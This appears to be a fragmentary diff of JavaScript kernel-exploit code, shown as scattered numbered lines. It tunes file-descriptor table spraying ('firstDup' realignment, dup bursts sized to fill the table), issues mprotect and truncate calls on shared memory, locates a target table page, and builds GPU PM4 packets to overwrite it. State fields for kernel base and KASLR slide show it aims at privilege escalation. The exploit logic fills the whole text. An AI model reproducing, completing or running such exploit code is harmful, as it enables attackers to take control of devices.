@@ -1,0 +1,40 @@
+4:// A/B (default ON; no-op at firstDup=14 where it reproduces MotoSquid's 82/98).
+5:// d9a/d15a hard-code firstDup=14 (96-14=82, 112-14=98); at firstDup=17 the
+7:// donor stops landing (tbB/tails=0 in ~85% of fd17 runs). When on, realign both
+8:// boundary bursts to the MEASURED firstDup, keeping each round's dup total and
+9:// the 8220 grand total. Set globalThis.FD17_REALIGN=false to force MotoSquid-exact.
+10:globalThis.FD17_REALIGN = (globalThis.FD17_REALIGN !== false);
+12:// free (mprotect-arm + trunc) moves from R9 to between d15a and d15b so the
+15:// Requires FD17_REALIGN on. Set globalThis.FD17_FRESH=true to enable.
+367:function p756FindTablePage(c2, q) {
+398:      if (fd >= q.firstDup && fd <= q.lastDup && fd < 16384 && !seen.has(fd)) { seen.add(fd); cands.push(fd); }
+412:      for (let fd = q.firstDup; fd <= q.lastDup; fd += P756_PROBE_PITCH) pushFd(fd);
+528:  q.firstDup = -1; q.lastDup = -1; q.preEndFd = -1;
+530:  q.exploitReady = false; q.p24pg = -1; q.p24FromC2 = false; q.tbBpg = -1; q.tbOff = -1; q.tbFp = '0'; q.tbCount = 0; q.candFds = []; q.hitFd = -1; q.fakeK = 0n; q.wantFake = -1; q.kBase = 0n; q.slide = 0n; q.slideCount = 0; q.readSafe = false; q.expRead = -1;
+720:    // fd17 realign: d9a=96-firstDup makes the fd table exactly full at 4096 when
+722:    const _d9aRe = (globalThis.FD17_REALIGN && q.firstDup > 0 && q.firstDup < 96);
+723:    const _d9a = _d9aRe ? (96 - q.firstDup) : 82;
+724:    const _d9b = 680 - _d9a; // R9 dup total fixed at 680 (598 at fd14, 601 at fd17)
+725:    calls.push({ raw: p756DupRaw(t, q.zeroFd, _d9a), tag: 'd9a' });
+729:      calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
+732:      calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
+750:    // fd17 realign: d15a=112-firstDup makes the table exactly full at 8192 before
+752:    const _d15aRe = (globalThis.FD17_REALIGN && q.firstDup > 0 && q.firstDup < 112);
+753:    const _d15a = _d15aRe ? (112 - q.firstDup) : 98;
+754:    const _d15b = 139 - _d15a; // d15a+d15b fixed at 139 (41 at fd14, 44 at fd17)
+755:    calls.push({ raw: p756DupRaw(t, q.zeroFd, _d15a), tag: 'd15a' });
+759:      calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
+762:      calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
+1286:    q.firstDup = rv('dupFirst');
+1290:    p756Sync('P756B', `mmP=0x${(mmP >>> 0).toString(16)}|mmD=0x${(mmD >>> 0).toString(16)}|mmC=0x${(mmC >>> 0).toString(16)}|mmS=0x${(mmS >>> 0).toString(16)}|zero=${zD},${zC},${zS}|ml=${ml}|wc=${wc}|rc=${rc}|sub=${sub}|slp=${sl}|pat=${patN}|ctl=${ctl}|firstDup=${q.firstDup}|err=${err}`);
+1291:    if (mmP !== P756_P || mmD !== P756_DST || mmC !== P756_CMD || mmS !== P756_SRC || zD !== P756_DST_LEN || zC !== P756_SZ || zS !== P756_SZ || ml !== 0 || wc !== P756_PAGES * 0x1c || rc !== P756_PAGES * 0x1c || sub !== 0 || sl !== 0 || !ctl || q.firstDup < 0) q.stop = true;
+1312:    const pdc = rv('mprotectCOW'), pdg = rv('mprotectGPUW'), tr0 = rv('trunc0');
+1313:    const pdc2 = rv('mprotectCOW2'), pdg2 = rv('mprotectGPUW2'), tr2b = rv('trunc2');
+1324:    const start = q.firstDup;
+1339:    let tb = p756FindTablePage(c2, q);
+1352:      q.p24FromC2 = useC2;
+1353:      const p24pg = tail.pg;
+1354:      q.p24pg = p24pg; q.tbBpg = tb.pg; q.tbOff = tb.s; q.tbFp = tb.fp; q.tbCount = tb.count; q.candFds = tb.cands;
+1418:      page24.set((useC2 ? c2.b : c1.b).subarray(p24pg * P756_SZ, (p24pg + 1) * P756_SZ), 0);
+1459:      p756BuildWritePm4(q.pm4W24, P756_SRC, (useC2 ? P756_P2 : P756_P) + p24pg * P756_SZ);
+1473:    p756Sync('P756E', `firstDup=${start}|lastDup=${end}|range=${start}..${end}:${cnt}:${q.closeEnabled ? 1 : 0}|mpc2=${mpc2}|mpg2=${mpg2}|tr2=${tr2}|c1cap8k=${c1.cap8k.join(',')}|c1cap16k=${c1.cap16k.join(',')}|c1tails=${q.leakCand.join(';')}|c1pages=${c1.pages}|c2cap8k=${c2.cap8k.join(',')}|c2cap16k=${c2.cap16k.join(',')}|c2tails=${c2.tails.map(t => `p${t.pg}:0x${t.val}:z${t.zero}`).join(';')}|c2pages=${c2.pages}|c1ptrs=${c1.ptrs.join(',')}|c2ptrs=${c2.ptrs.join(',')}|note=${note}|err=${err}`);
